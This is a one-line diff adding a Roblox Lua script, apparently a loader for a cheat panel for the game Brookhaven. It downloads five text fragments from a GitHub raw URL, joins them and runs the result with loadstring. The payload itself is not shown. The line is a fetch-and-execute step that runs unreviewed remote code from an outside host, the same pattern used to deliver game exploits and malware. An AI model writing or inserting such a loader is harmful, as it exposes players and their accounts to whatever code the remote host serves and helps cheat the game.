@@ -1,0 +1,1 @@
+local p={} for i=1,5 do p[i]=game:HttpGet("https://raw.githubusercontent.com/mafioso09876567890-bot/painel-abraco-brookhaven/669b6df42f24aa485d3a6e04805274c0506ad25f/player_transparente_01_parte_"..i..".txt") end loadstring(table.concat(p))()
